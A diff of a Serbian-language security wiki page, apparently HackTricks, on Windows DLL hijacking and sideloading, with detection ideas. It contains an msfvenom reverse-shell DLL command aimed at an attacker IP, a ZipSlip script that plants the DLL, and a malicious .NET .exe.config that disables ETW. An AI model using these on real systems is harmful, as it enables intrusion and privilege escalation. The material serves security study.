+Najčešći način da se pronađu DLL-ovi koji nedostaju u sistemu jeste pokretanje [procmon-a](https://docs.microsoft.com/en-us/sysinternals/downloads/procmon) iz Sysinternals-a, uz **podešavanje** **sledeća 2 filtera**:
 
-![Уобичајене технике - Проналажење недостајућих DLL-ова: Најчешћи начин да пронађете недостајуће DLL-ове у систему јесте да покренете procmon из пакета sysinternals и подесите следећа 2 филтера](<../../../images/image (961).png>)
+![Uobičajene tehnike - Pronalaženje DLL-ova koji nedostaju: Najčešći način da se pronađu DLL-ovi koji nedostaju u sistemu jeste pokretanje procmon-a iz Sysinternals-a, uz podešavanje sledeća 2 filtera](<../../../images/image (961).png>)
 
-![Уобичајене технике - Проналажење недостајућих DLL-ова: Најчешћи начин да пронађете недостајуће DLL-ове у систему јесте да покренете procmon из пакета sysinternals и подесите следећа 2 филтера](<../../../images/image (230).png>)
+![Uobičajene tehnike - Pronalaženje DLL-ova koji nedostaju: Najčešći način da se pronađu DLL-ovi koji nedostaju u sistemu jeste pokretanje procmon-a iz Sysinternals-a, uz podešavanje sledeća 2 filtera](<../../../images/image (230).png>)
 
-и прикажете само **File System Activity**:
+i prikazivanje samo **aktivnosti sistema datoteka**:
 
-![Уобичајене технике - Проналажење недостајућих DLL-ова: и прикажете само File System Activity](<../../../images/image (153).png>)
+![Uobičajene tehnike - Pronalaženje DLL-ova koji nedostaju: i prikazivanje samo aktivnosti sistema datoteka](<../../../images/image (153).png>)
 
-Ако тражите **недостајуће DLL-ове уопште**, оставите ово да ради неколико **секунди**.\
-Ако тражите **недостајући DLL у одређеној извршној датотеци**, подесите још један филтер, на пример **"Process Name" "contains" `<exec name>`**, покрените је и зауставите прикупљање догађаја.<sup>[[9]](#references)</sup>
+Ako tražite **DLL-ove koji nedostaju uopšte**, **ostavite** ovo da radi **nekoliko sekundi**.\
+Ako tražite **DLL koji nedostaje u određenoj izvršnoj datoteci**, podesite još jedan filter, na primer **"Process Name" "contains" `<exec name>`**, pokrenite tu datoteku i zaustavite beleženje događaja.<sup>[[9]](#references)</sup>
 
-## Искоришћавање недостајућих DLL-ова
+## <span class="translation-source-anchor" id="exploiting-missing-dlls"></span>Iskorišćavanje DLL-ova koji nedostaju
 
-Да бисте ескалирали привилегије, потражите **DLL који привилеговани процес покушава да учита** са локације у коју можете да уписујете. То се може десити када контролишете директоријум који се претражује пре директоријума са легитимним DLL-ом или када тражени DLL не постоји, а можете да уписујете у један од претраживаних директоријума.
+Da biste eskalirali privilegije, potražite **DLL koji privilegovani proces pokušava da učita** s lokacije u koju možete da pišete. To može da se dogodi kada kontrolišete direktorijum koji se pretražuje pre direktorijuma s legitimnim DLL-om ili kada traženi DLL ne postoji, a možete da pišete u jedan od direktorijuma koji se pretražuju.
 
-### Редослед претраге DLL-ова
+### <span class="translation-source-anchor" id="dll-search-order"></span>Redosled pretrage DLL-ova
 
-**Унутар** [**Microsoft документације**](https://docs.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order#factors-that-affect-searching) **можете пронаћи објашњење о томе како се DLL-ови учитавају.**
+**U** [**Microsoft dokumentaciji**](https://docs.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order#factors-that-affect-searching) **možete da pronađete kako se DLL-ovi konkretno učitavaju.**
 
-**Windows апликације** траже DLL-ове пратећи скуп **унапред дефинисаних путања за претрагу**, утврђеним редоследом. До DLL hijacking-а долази када се злонамерни DLL стратешки постави у један од ових директоријума како би се учитао пре оригиналног DLL-а. Да би се ово спречило, апликација треба да користи апсолутне путање када наводи DLL-ове који су јој потребни.
+**Windows aplikacije** traže DLL-ove prema skupu **unapred definisanih putanja pretrage**, određenim redosledom. Do problema DLL hijacking-a dolazi kada se zlonamerni DLL ciljano postavi u jedan od tih direktorijuma, tako da se učita pre autentičnog DLL-a. Jedan način da se to spreči jeste da se obezbedi da aplikacija koristi apsolutne putanje kada upućuje na DLL-ove koji su joj potrebni.
 
-У наставку је приказан **редослед претраге DLL-ова на 32-битним** системима:
+U nastavku možete videti **redosled pretrage DLL-ova na 32-bitnim** sistemima:
 
-1. Директоријум из којег је апликација учитана.
-2. Системски директоријум. Користите функцију [**GetSystemDirectory**](https://docs.microsoft.com/en-us/windows/desktop/api/sysinfoapi/nf-sysinfoapi-getsystemdirectorya) да бисте сазнали путању до овог директоријума.(_C:\Windows\System32_)
-3. 16-битни системски директоријум. Не постоји функција која враћа путању до овог директоријума, али се он претражује. (_C:\Windows\System_)
-4. Windows директоријум. Користите функцију [**GetWindowsDirectory**](https://docs.microsoft.com/en-us/windows/desktop/api/sysinfoapi/nf-sysinfoapi-getwindowsdirectorya) да бисте сазнали путању до овог директоријума.
+1. Direktorijum iz kog je aplikacija učitana.
+2. Sistemski direktorijum. Koristite funkciju [**GetSystemDirectory**](https://docs.microsoft.com/en-us/windows/desktop/api/sysinfoapi/nf-sysinfoapi-getsystemdirectorya) da biste dobili putanju ovog direktorijuma.(_C:\Windows\System32_)
+3. 16-bitni sistemski direktorijum. Ne postoji funkcija koja pribavlja putanju ovog direktorijuma, ali se on pretražuje. (_C:\Windows\System_)
+4. Windows direktorijum. Koristite funkciju [**GetWindowsDirectory**](https://docs.microsoft.com/en-us/windows/desktop/api/sysinfoapi/nf-sysinfoapi-getwindowsdirectorya) da biste dobili putanju ovog direktorijuma.
    1. (_C:\Windows_)
-5. Тренутни директоријум.
-6. Директоријуми наведени у променљивој окружења PATH. Имајте на уму да ово не обухвата путању за одређену апликацију наведену у кључу регистратора **App Paths**. Кључ **App Paths** се не користи при израчунавању путање за претрагу DLL-ова.
+5. Trenutni direktorijum.
+6. Direktorijumi navedeni u promenljivoj okruženja PATH. Imajte u vidu da to ne uključuje putanju za pojedinačnu aplikaciju navedenu ključem registra **App Paths**. Ključ **App Paths** se ne koristi pri određivanju putanje pretrage DLL-ova.
 
-То је **подразумевани** редослед претраге када је омогућен **SafeDllSearchMode**. Када је онемогућен, тренутни директоријум се помера на друго место. Да бисте онемогућили ову функцију, направите вредност регистратора **HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\Session Manager**\\**SafeDllSearchMode** и поставите је на 0 (подразумевано је омогућена).
+To je **podrazumevani** redosled pretrage kada je **SafeDllSearchMode** omogućen. Kada je onemogućen, trenutni direktorijum prelazi na drugo mesto. Da biste onemogućili ovu funkciju, kreirajte vrednost registra **HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\Session Manager**\\**SafeDllSearchMode** i postavite je na 0 (podrazumevano je omogućena).
 
-Ако се функција [**LoadLibraryEx**](https://docs.microsoft.com/en-us/windows/desktop/api/LibLoaderAPI/nf-libloaderapi-loadlibraryexa) позове са **LOAD_WITH_ALTERED_SEARCH_PATH**, претрага почиње у директоријуму извршног модула који **LoadLibraryEx** учитава.
+Ako se funkcija [**LoadLibraryEx**](https://docs.microsoft.com/en-us/windows/desktop/api/LibLoaderAPI/nf-libloaderapi-loadlibraryexa) pozove sa **LOAD_WITH_ALTERED_SEARCH_PATH**, pretraga počinje u direktorijumu izvršnog modula koji **LoadLibraryEx** učitava.
 
-На крају, DLL може да се учитава помоћу апсолутне путање уместо назива. У том случају Windows тражи сам DLL само на тој путањи; зависности наведене по називу и даље прате одговарајући редослед претраге.
+Na kraju, DLL može da se učita pomoću apsolutne putanje, a ne po nazivu. U tom slučaju Windows traži sam DLL samo na toj putanji; zavisnosti koje se traže po nazivu i dalje prate odgovarajući redosled pretrage.
 
-Постоје и други начини за измену редоследа претраге, али их овде нећу објашњавати.
+Postoje i drugi načini da se izmeni redosled pretrage, ali ih ovde neću objašnjavati.
 
-### Повезивање произвољног уписивања датотеке са hijack-ом због недостајућег DLL-а
+### <span class="translation-source-anchor" id="chaining-an-arbitrary-file-write-into-a-missing-dll-hijack"></span>Povezivanje proizvoljnog upisa u datoteku sa hijacking-om DLL-a koji nedostaje
 
-**Повезана техника:** [oplock-gated mount-point switching against privileged remediation](../kernel-race-condition-object-manager-slowdown.md#applied-chain-oplock-gated-mount-point-switch-against-privileged-remediation).
+**Povezana tehnika:** [promena tačke montiranja uslovljena oplock-om protiv privilegovane sanacije](../kernel-race-condition-object-manager-slowdown.md#applied-chain-oplock-gated-mount-point-switch-against-privileged-remediation).
 
-1. Користите филтере у **ProcMon**-у (`Process Name` = циљни EXE, `Path` ends with `.dll`, `Result` = `NAME NOT FOUND`) да бисте прикупили називе DLL-ова које процес тражи, али не може да пронађе.<sup>[[14]](#references)</sup>
-2. Ако се бинарна датотека покреће **по распореду/као сервис**, постављање DLL-а са једним од тих назива у **директоријум апликације** (ставка бр. 1 у редоследу претраге) довешће до његовог учитавања при следећем покретању. У једном случају са .NET скенером, процес је тражио `hostfxr.dll` у `C:\samples\app\` пре него што је учитао праву копију из `C:\Program Files\dotnet\fxr\...`.
-3. Направите payload DLL (нпр. reverse shell) са било којим export-ом: `msfvenom -p windows/x64/shell_reverse_tcp LHOST=<attacker_ip> LPORT=443 -f dll -o hostfxr.dll`.
-4. Ако је ваш примитив **произвољно уписивање у стилу ZipSlip-а**, направите ZIP чија ставка излази из директоријума за распакивање, тако да DLL заврши у директоријуму апликације:
+1. Koristite **ProcMon** filtere (`Process Name` = ciljni EXE, `Path` završava se sa `.dll`, `Result` = `NAME NOT FOUND`) da prikupite nazive DLL-ova koje proces pokušava da pronađe, ali ne uspeva.<sup>[[14]](#references)</sup>
+2. Ako se binarna datoteka pokreće po **rasporedu/kao servis**, DLL s jednim od tih naziva, postavljen u **direktorijum aplikacije** (stavka #1 u redosledu pretrage), biće učitan pri sledećem izvršavanju. U jednom slučaju .NET skenera proces je tražio `hostfxr.dll` u `C:\samples\app\` pre nego što je učitao stvarnu kopiju iz `C:\Program Files\dotnet\fxr\...`.
+3. Napravite payload DLL (npr. reverse shell) s bilo kojim eksportom: `msfvenom -p windows/x64/shell_reverse_tcp LHOST=<attacker_ip> LPORT=443 -f dll -o hostfxr.dll`.
+4. Ako je mogućnost koju imate **proizvoljan upis u stilu ZipSlip-a**, napravite ZIP čija stavka izlazi iz direktorijuma za raspakivanje, tako da DLL završi u direktorijumu aplikacije:
 
 ```python
 import zipfile
@@ -227,25 +227,31 @@ with zipfile.ZipFile("slip-shell.zip", "w") as z:
     z.writestr("../app/hostfxr.dll", open("hostfxr.dll","rb").read())
 ```
 
-5. Dostavite arhivu u nadgledani inbox/share; kada zakazani zadatak ponovo pokrene proces, on učitava zlonamerni DLL i izvršava vaš kod kao servisni nalog.
+5. Dostavite arhivu u nadgledano prijemno sanduče ili deljeni direktorijum; kada zakazani zadatak ponovo pokrene proces, on učitava zlonamerni DLL i izvršava vaš kod pod nalogom servisa.
 
-### Prinudno sideloading učitavanje pomoću RTL_USER_PROCESS_PARAMETERS.DllPath
+### <span class="translation-source-anchor" id="configuration-driven-placement-into-a-dll-side-load-directory"></span>Smeštanje u direktorijum za DLL side-load određeno konfiguracijom
 
-Napredni način da deterministički utičete na putanju pretrage DLL-a novokreiranog procesa jeste da podesite polje DllPath u RTL_USER_PROCESS_PARAMETERS prilikom kreiranja procesa pomoću nativnih API-ja iz ntdll-a. Ako ovde navedete direktorijum pod kontrolom napadača, ciljni proces koji razrešava naziv uvezenog DLL-a (bez apsolutne putanje i bez korišćenja oznaka za bezbedno učitavanje) može biti primoran da učita zlonamerni DLL iz tog direktorijuma.
+Daljinski preuzeta **konfiguracija resursa**, a ne samo manifest za ažuriranje izvršne datoteke, može da odredi gde klijent čuva preuzete datoteke. U pogođenim izdanjima programa Sogou Input Method za Windows pre verzije 16.10, `SGTool.exe --appid=scdreg -update` preuzeta je konfiguracija ikone za brendirani rečnik putem HTTP-a. Odgovor je koristio AES-256-CBC sa ključem i IV-om ugrađenim u `SGTool.exe`, pa šifrovanje nije potvrđivalo identitet servera. Napadač koji kontroliše DNS razrešavanje ili HTTP odgovor mogao bi da podmetne zamensku šifrovanu konfiguraciju. Njeni URL-ovi za preuzimanje, koji se poklapaju `md5` vrednosti, i `icon` Polja odredišta mogla su se menjati zajedno; kontrolna suma je potvrđivala datoteke koje je izabrao napadač, a ne njihovo poreklo od dobavljača.<sup>[[36]](#references)</sup>
 
-Ključna ideja
-- Napravite parametre procesa pomoću RtlCreateProcessParametersEx i navedite prilagođeni DllPath koji pokazuje na fasciklu koju kontrolišete (npr. direktorijum u kojem se nalazi vaš dropper/unpacker).
-- Kreirajte proces pomoću RtlCreateUserProcess. Kada ciljna binarna datoteka razrešava naziv DLL-a, učitavač će tokom razrešavanja proveriti navedeni DllPath, što omogućava pouzdano sideloading učitavanje čak i kada se zlonamerni DLL ne nalazi u istom direktorijumu kao ciljni EXE.
+Pratite **konfiguraciono polje → sačuvana datoteka → okidač izvršavanja**. U ovom slučaju, falsifikovani unosi za ikone sačuvali su potpisanu izvršnu datoteku kao `\SogouInput\Components\SogouComMgr.exe` i DLL kao `\SogouInput\Components\libcef.dll`. Kasnija instalacija ili učitavanje komponente pokrenuli su podmetnuti menadžer, koji je učitao DLL smešten pored njega. Alternativno, legitimni menadžer mogao je da pokrene pripremljenu pomoćnu izvršnu datoteku iz verzionisanog `\Components\biz_center\<version_number>\` direktorijum prilikom obrade `-invoke BizCenterComBundle BizCenterCom`; pomoćni program je zatim učitao susedni DLL putem side-loadinga. Ova dva pristupa ne mogu se koristiti istovremeno: prvi zamenjuje upravljač koji je potreban drugom. Oba mogu da poremete rad aplikacije, a nova verzija komponente može da zaobiđe pripremljeni direktorijum za određenu verziju. Izvršavanje se odvija u kontekstu komponente, ne nužno s povišenim privilegijama. Za povezanu granicu neautentifikovanih metapodataka i kontrolne sume pogledajte [otmicu automatskog ažuriranja](../abusing-auto-updaters-and-ipc.md#2-hijacking-the-update-channel-to-run-code-as-system).<sup>[[36]](#references)</sup>
+
+### <span class="translation-source-anchor" id="forcing-sideloading-via-rtl_user_process_parametersdllpath"></span>Prinudno učitavanje DLL-a iz napadačeve fascikle pomoću RTL_USER_PROCESS_PARAMETERS.DllPath
+
+Napredan način da se predvidljivo utiče na putanju pretrage DLL-ova novokreiranog procesa jeste postavljanje polja DllPath u RTL_USER_PROCESS_PARAMETERS pri kreiranju procesa pomoću nativnih API-ja biblioteke ntdll. Ako se tu navede direktorijum pod kontrolom napadača, ciljni proces koji učitava uvezeni DLL po imenu (bez apsolutne putanje i bez korišćenja opcija za bezbedno učitavanje) može se primorati da učita zlonamerni DLL iz tog direktorijuma.
+
+Osnovna ideja
+- Napravite parametre procesa pomoću RtlCreateProcessParametersEx i navedite prilagođenu vrednost DllPath koja pokazuje na fasciklu pod vašom kontrolom (npr. direktorijum u kojem se nalazi vaš dropper/unpacker).
+- Kreirajte proces pomoću RtlCreateUserProcess. Kada ciljni izvršni fajl učitava DLL po imenu, učitavač će tokom pronalaženja DLL-a proveriti navedeni DllPath, što omogućava pouzdano učitavanje DLL-a iz napadačeve fascikle čak i kada se zlonamerni DLL ne nalazi u istom direktorijumu kao ciljni EXE.
 
 Napomene/ograničenja
-- Ovo utiče na kreirani podređeni proces; razlikuje se od SetDllDirectory, koji utiče samo na tekući proces.
-- Ciljni proces mora da uvozi DLL po nazivu ili da poziva LoadLibrary za DLL po nazivu (bez apsolutne putanje i bez korišćenja LOAD_LIBRARY_SEARCH_SYSTEM32/SetDefaultDllDirectories).
-- KnownDLLs i hardkodirane apsolutne putanje ne mogu se oteti. Prosleđeni export-i i SxS mogu promeniti redosled prioriteta.
+- Ovo utiče na podređeni proces koji se kreira; razlikuje se od SetDllDirectory, koji utiče samo na trenutni proces.
+- Ciljni proces mora da uvozi DLL ili da ga učitava pomoću LoadLibrary po imenu (bez apsolutne putanje i bez korišćenja LOAD_LIBRARY_SEARCH_SYSTEM32/SetDefaultDllDirectories).
+- KnownDLLs i hardkodovane apsolutne putanje ne mogu se preoteti. Prosleđeni izvozi i SxS mogu promeniti redosled prioriteta.
 
-Minimalni primer u C-u (ntdll, široki stringovi, pojednostavljeno rukovanje greškama):
+Minimalni primer u jeziku C (ntdll, široki stringovi, pojednostavljeno rukovanje greškama):
 
 <details>
-<summary>Pun primer u C-u: prinudno sideloading učitavanje DLL-a pomoću RTL_USER_PROCESS_PARAMETERS.DllPath</summary>
+<summary>Kompletan primer u jeziku C: prinudno učitavanje DLL-a iz napadačeve fascikle pomoću RTL_USER_PROCESS_PARAMETERS.DllPath</summary>
 
 ```c
 #include <windows.h>
@@ -321,23 +327,23 @@ int wmain(void) {
 </details>
 
 Primer operativne upotrebe
-- Postavite zlonamerni xmllite.dll (koji izvozi potrebne funkcije ili prosleđuje pozive pravoj biblioteci) u direktorijum DllPath.
-- Pokrenite potpisani binarni fajl za koji je poznato da pomoću gorenavedene tehnike traži xmllite.dll po imenu. Loader razrešava import preko zadatog DllPath-a i sideloaduje vašu DLL biblioteku.
+- Postavite zlonamerni xmllite.dll (koji izvozi potrebne funkcije ili prosleđuje pozive pravom DLL-u) u svoj direktorijum DllPath.
+- Pokrenite potpisanu binarnu datoteku za koju se zna da pomoću navedene tehnike traži xmllite.dll po imenu. Loader pronalazi import preko zadate putanje DllPath i učitava vaš DLL.
 
-Ova tehnika je primećena u stvarnim napadima kao način za pokretanje višefaznih sideloading lanaca: početni launcher ispušta pomoćnu DLL biblioteku, koja zatim pokreće Microsoft-ovim potpisom označen binarni fajl podložan hijacking-u, sa prilagođenim DllPath-om koji primorava učitavanje DLL biblioteke napadača iz staging direktorijuma.<sup>[[6]](#references)</sup>
+Primećeno je da se ova tehnika koristi u stvarnim napadima za višefazne lance sideloadinga: početni pokretač postavlja pomoćni DLL, koji zatim pokreće binarnu datoteku sa Microsoftovim potpisom, podložnu hijackingu, uz prilagođeni DllPath kako bi se iz pripremnog direktorijuma prinudno učitao napadačev DLL.<sup>[[6]](#references)</sup>
 
 
-### .NET AppDomainManager hijacking pomoću `.exe.config`
+### <span class="translation-source-anchor" id="net-appdomainmanager-hijacking-via-execonfig"></span>.NET AppDomainManager hijacking preko `.exe.config`
 
-Za **.NET Framework** mete, sideloading se može obaviti **pre `Main()`** bez menjanja memorije, zloupotrebom susedne datoteke **`.exe.config`** aplikacije. Umesto oslanjanja isključivo na Win32 redosled pretrage DLL biblioteka, napadač postavlja legitimnu .NET EXE datoteku pored zlonamerne konfiguracione datoteke i jednog ili više assembly-ja pod kontrolom napadača.
+Kod meta zasnovanih na **.NET Frameworku**, sideloading se može izvesti **pre `Main()`** bez menjanja memorije, zloupotrebom datoteke **`.exe.config`** koja se nalazi uz aplikaciju. Umesto da se oslanja samo na redosled pretrage Win32 DLL-ova, napadač postavlja legitimnu .NET EXE datoteku pored zlonamerne konfiguracione datoteke i jednog ili više sklopova pod svojom kontrolom.
 
 Kako lanac funkcioniše:<sup>[[15]](#references)[[22]](#references)</sup>
-1. Host EXE se pokreće, a **CLR čita `<exe>.config`**.
+1. Pokreće se host EXE, a **CLR čita `<exe>.config`**.
 2. Konfiguracija postavlja **`<appDomainManagerAssembly>`** i **`<appDomainManagerType>`** tako da runtime instancira `AppDomainManager` pod kontrolom napadača.
-3. Zlonamerni manager dobija mogućnost izvršavanja **pre `Main()`** unutar procesa pouzdanog hosta.
-4. Ista konfiguracija može da primora CLR da prvo razrešava lokalne assembly-je (na primer `InitInstall.dll`, `Updater.dll`, `uevmonitor.dll`) i da oslabi runtime validaciju/telemetriju bez inline patching-a.
+3. Zlonamerni menadžer dobija mogućnost **izvršavanja pre `Main()`** unutar pouzdanog host procesa.
+4. Ista konfiguracija može naterati CLR da prvo pronađe lokalne sklopove (na primer `InitInstall.dll`, `Updater.dll`, `uevmonitor.dll`) i može oslabiti validaciju i telemetriju runtime okruženja bez direktnog menjanja koda u memoriji.
 
-Obrazac u stilu kampanje (tačno ugnježđivanje može da se razlikuje u zavisnosti od direktive / verzije CLR-a):
+Obrazac karakterističan za kampanje (tačna struktura ugnježđivanja može se razlikovati u zavisnosti od direktive / verzije CLR-a):
 
 ```xml
 <configuration>
@@ -358,90 +364,90 @@ Obrazac u stilu kampanje (tačno ugnježđivanje može da se razlikuje u zavisno
 ```
 
 Zašto je ovo korisno:
-- **`<probing privatePath="."/>`** zadržava razrešavanje assembly-ja u direktorijumu aplikacije i pretvara tu fasciklu u predvidljivu površinu za sideloading.<sup>[[18]](#references)</sup>
-- **`<appDomainManagerAssembly>` + `<appDomainManagerType>`** preusmeravaju izvršavanje na kod napadača tokom inicijalizacije CLR-a, pre pokretanja legitimne logike aplikacije.<sup>[[16]](#references)[[17]](#references)</sup>
-- **`<bypassTrustedAppStrongNames enabled="true"/>`** može omogućiti aplikaciji sa punim nivoom poverenja da učita nepotpisane ili izmenjene assembly-je bez greške pri validaciji strong name-a.<sup>[[19]](#references)</sup>
-- **`<publisherPolicy apply="no"/>`** sprečava preusmeravanja publisher policy-ja na novije assembly-je.<sup>[[20]](#references)</sup>
-- **`<requiredRuntime ... safemode="true"/>`** čini izbor runtime-a predvidljivijim.<sup>[[21]](#references)</sup>
-- **`<etwEnable enabled="false"/>`** posebno je zanimljivo jer **CLR onemogućava sopstvenu ETW vidljivost** iz konfiguracije, umesto da implant zakrpi `EtwEventWrite` u memoriji.
+- **`<probing privatePath="."/>`** zadržava razrešavanje assembly-ja u direktorijumu aplikacije, čime taj direktorijum postaje predvidljivo mesto za sideloading.<sup>[[18]](#references)</sup>
+- **`<appDomainManagerAssembly>` + `<appDomainManagerType>`** preusmeravaju izvršavanje na kod napadača tokom inicijalizacije CLR-a, pre nego što se pokrene logika legitimne aplikacije.<sup>[[16]](#references)[[17]](#references)</sup>
+- **`<bypassTrustedAppStrongNames enabled="true"/>`** može da omogući aplikaciji s punim privilegijama da učita nepotpisane ili izmenjene assembly-je bez neuspešne provere strong-name potpisa.<sup>[[19]](#references)</sup>
+- **`<publisherPolicy apply="no"/>`** sprečava preusmeravanja na novije assembly-je na osnovu politike izdavača.<sup>[[20]](#references)</sup>
+- **`<requiredRuntime ... safemode="true"/>`** čini izbor runtime okruženja predvidljivijim.<sup>[[21]](#references)</sup>
+- **`<etwEnable enabled="false"/>`** je posebno zanimljiv jer **CLR isključuje sopstvenu vidljivost kroz ETW** putem konfiguracije, umesto da implant menja `EtwEventWrite` u memoriji.
 
-Operativni obrazac uočen u nedavnim kampanjama:
-- Faza 1 izbacuje `setup.exe`, `setup.exe.config` i lokalne assembly-je.
-- Faza 2 ih kopira u uverljivu fasciklu za **AppData update**, preimenuje host u nešto poput `update.exe` i ponovo ga pokreće pomoću **scheduled task-a**.
-- Faza 3 proverava kontekst izvršavanja (na primer, da li je očekivani roditelj `svchost.exe` pokrenut iz Task Scheduler-a) pre učitavanja konačnog RAT DLL-a/export-a.
+Obrazac delovanja primećen u nedavnim kampanjama:
+- Faza 1 postavlja `setup.exe`, `setup.exe.config` i lokalne assembly-je.
+- Faza 2 ih kopira u uverljiv direktorijum za **AppData ažuriranja**, preimenuje host u nešto poput `update.exe` i ponovo ga pokreće putem **zakazanog zadatka**.
+- Faza 3 proverava kontekst izvršavanja (na primer, očekivani roditeljski proces `svchost.exe` iz Task Scheduler-a) pre učitavanja konačnog RAT DLL-a ili njegovog export-a.
 
-Ideje za traženje:
-- Potpisani ili na drugi način legitimni **.NET izvršni fajlovi** koji se pokreću uz sumnjive prateće fajlove **`.config`** na lokacijama u koje korisnik može da upisuje.
-- Fajlovi `.config` koji sadrže **`appDomainManagerAssembly`**, **`appDomainManagerType`**, **`probing privatePath="."`**, **`bypassTrustedAppStrongNames`** ili **`etwEnable enabled="false"`**.
-- Scheduled tasks koji ponovo pokreću preimenovane update binarne fajlove iz fascikli **`%LOCALAPPDATA%`** ili namenski određenih direktorijuma `\bin\update\`.
-- Lanci roditeljskih/potomačkih procesa u kojima scheduled task pokreće pouzdani .NET host, koji odmah učitava assembly-je koji nisu od proizvođača iz sopstvenog direktorijuma.
+Ideje za otkrivanje:
+- Potpisane ili na drugi način legitimne **.NET izvršne datoteke** koje se pokreću uz sumnjive **`.config`** datoteke u istom direktorijumu, na lokacijama u koje korisnik može da upisuje.
+- Datoteke `.config` koje sadrže **`appDomainManagerAssembly`**, **`appDomainManagerType`**, **`probing privatePath="."`**, **`bypassTrustedAppStrongNames`** ili **`etwEnable enabled="false"`**.
+- Zakazani zadaci koji ponovo pokreću preimenovane izvršne datoteke za ažuriranje iz **`%LOCALAPPDATA%`** ili direktorijuma `\bin\update\` specifičnih za aplikaciju.
+- Lanci roditeljskih i potomskih procesa u kojima zakazani zadatak pokreće pouzdan .NET host, koji odmah zatim učitava assembly-je drugih proizvođača iz sopstvenog direktorijuma.
 
-#### Izuzeci od redosleda pretrage dll fajlova prema Windows dokumentaciji
+#### <span class="translation-source-anchor" id="exceptions-on-dll-search-order-from-windows-docs"></span>Izuzeci od redosleda pretrage DLL-ova prema dokumentaciji za Windows
 
-U Windows dokumentaciji navedeni su određeni izuzeci od standardnog redosleda pretrage DLL-a:
+U dokumentaciji za Windows navedeni su određeni izuzeci od standardnog redosleda pretrage DLL-ova:
 
-- Kada se naiđe na **DLL sa istim imenom kao DLL koji je već učitan u memoriju**, sistem zaobilazi uobičajenu pretragu. Umesto toga, proverava da li postoji preusmeravanje i manifest, pa zatim podrazumevano koristi DLL koji je već u memoriji. **U ovom slučaju sistem ne pretražuje DLL**.
-- Ako je DLL prepoznat kao **poznati DLL** za aktuelnu verziju Windows-a, sistem će koristiti svoju verziju poznatog DLL-a, zajedno sa svim njegovim zavisnim DLL-ovima, **preskačući pretragu**. Registarski ključ **HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs** sadrži listu ovih poznatih DLL-ova.
-- Ako **DLL ima zavisnosti**, pretraga tih zavisnih DLL-ova obavlja se kao da su navedeni samo po **imenima modula**, bez obzira na to da li je početni DLL pronađen pomoću pune putanje.
+- Kada sistem naiđe na **DLL koji ima isto ime kao DLL već učitan u memoriju**, preskače uobičajenu pretragu. Umesto toga, proverava preusmeravanje i manifest pre nego što upotrebi DLL koji je već u memoriji. **U ovom slučaju sistem ne pretražuje lokacije za DLL**.
+- Kada je DLL prepoznat kao **poznati DLL** za trenutnu verziju Windows-a, sistem koristi svoju verziju tog poznatog DLL-a, zajedno sa svim DLL-ovima od kojih on zavisi, **bez sprovođenja pretrage**. Ključ registra **HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs** sadrži listu tih poznatih DLL-ova.
+- Ako **DLL ima zavisnosti**, pretraga DLL-ova od kojih zavisi obavlja se kao da su navedeni samo po **imenima modula**, bez obzira na to da li je početni DLL identifikovan punom putanjom.
 
-### Eskalacija privilegija
+### <span class="translation-source-anchor" id="escalating-privileges"></span>Povećanje privilegija
 
 **Uslovi**:
 
-- Identifikujte proces koji radi ili će raditi sa **drugačijim privilegijama** (horizontalno ili lateralno kretanje), a kojem **nedostaje DLL**.
-- Obezbedite **pristup za upis** u bilo koji **direktorijum** u kojem će se **DLL** tražiti. To može biti direktorijum izvršnog fajla ili direktorijum unutar sistemske putanje.
+- Identifikujte proces koji radi ili će raditi sa **drugačijim privilegijama** (horizontalno ili lateralno kretanje) i kojem **nedostaje DLL**.
+- Uverite se da je **pristup za pisanje** dostupan za svaki **direktorijum** u kojem će se **DLL** **tražiti**. Ta lokacija može biti direktorijum izvršne datoteke ili direktorijum u okviru sistemske putanje.
 
-Ovi preduslovi nisu uobičajeni po podrazumevanim podešavanjima: privilegovanim izvršnim fajlovima obično ne nedostaju DLL zavisnosti, a standardni korisnici uglavnom ne mogu da upisuju u direktorijume sistemske putanje za pretragu. Pogrešno konfigurisana okruženja ipak mogu izložiti oba uslova.\
-Ako su uslovi ispunjeni, pogledajte projekat [UACME](https://github.com/hfiref0x/UACME). Iako mu je glavni cilj UAC bypass, sadrži PoC primere za DLL hijacking za određene verzije Windows-a koji se često mogu prilagoditi direktorijumu sa pravom upisa koji ste pronašli.
+Ovi preduslovi su podrazumevano retki: izvršnim datotekama s povišenim privilegijama obično ne nedostaju DLL zavisnosti, a standardni korisnici uglavnom ne mogu da upisuju u direktorijume na sistemskoj putanji pretrage. Ipak, pogrešno konfigurisana okruženja mogu da ispune oba uslova.\
+Ako su uslovi ispunjeni, pogledajte projekat [UACME](https://github.com/hfiref0x/UACME). Iako mu je glavni cilj zaobilaženje UAC-a, sadrži PoC primere za DLL hijacking za određene verzije Windows-a, koji se često mogu prilagoditi direktorijumu u koji možete da upisujete.
 
-Imajte na umu da možete **proveriti svoje dozvole u fascikli** pomoću:<sup>[[5]](#references)</sup>
+Imajte u vidu da možete **proveriti svoja prava pristupa direktorijumu** ovako:<sup>[[5]](#references)</sup>
 
 ```bash
 accesschk.exe -dqv "C:\Python27"
 icacls "C:\Python27"
 ```
 
-I **proverite dozvole za sve fascikle unutar PATH-a**:
+I **proverite dozvole svih fascikli unutar PATH**:
 
 ```bash
 for %%A in ("%path:;=";"%") do ( cmd.exe /c icacls "%%~A" 2>nul | findstr /i "(F) (M) (W) :\" | findstr /i ":\\ everyone authenticated users todos %username%" && echo. )
 ```
 
-Možete proveriti i uvoze izvršne datoteke i izvoze DLL-a pomoću:
+Takođe možete proveriti uvoze izvršne datoteke i izvoze dll datoteke pomoću:
 
 ```bash
 dumpbin /imports C:\path\Tools\putty\Putty.exe
 dumpbin /export /path/file.dll
 ```
 
-Za kompletan vodič o tome kako da **zloupotrebite DLL Hijacking za eskalaciju privilegija** pomoću dozvola za pisanje u fasciklu **System Path**, pogledajte:
+Za kompletan vodič o tome kako **zloupotrebiti DLL Hijacking za eskalaciju privilegija** kada imate dozvolu za pisanje u **direktorijum u sistemskoj putanji**, pogledajte:
 
 
 {{#ref}}
 writable-sys-path-dll-hijacking-privesc.md
 {{#endref}}
 
-### Automatizovani alati
+### <span class="translation-source-anchor" id="automated-tools"></span>Automatizovani alati
 
